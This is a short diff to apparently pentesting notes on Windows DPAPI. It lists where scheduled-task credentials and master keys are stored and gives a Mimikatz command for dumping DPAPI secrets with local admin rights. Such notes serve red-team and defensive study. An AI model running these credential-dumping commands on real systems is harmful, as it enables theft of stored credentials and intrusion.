@@ -34,9 +34,6 @@ Credentials stored by scheduled tasks are stored in (requires admin to access):
 C:\Windows\System32\config\systemprofile\AppData\Local\Microsoft\Credentials\
 ```
 
-
-
-
 # Master Key
 
 The master key is represented by a GUID stored in:
@@ -49,7 +46,7 @@ C:\Users\<username>\AppData\Roaming\Microsoft\Protect\<SID>
 
 ## Mimikatz
 
-- Needs local admin access
+- Needs local admin access, look out for the GUID representing the key. 
 
 ```
 mimikatz !sekurlsa::dpapi
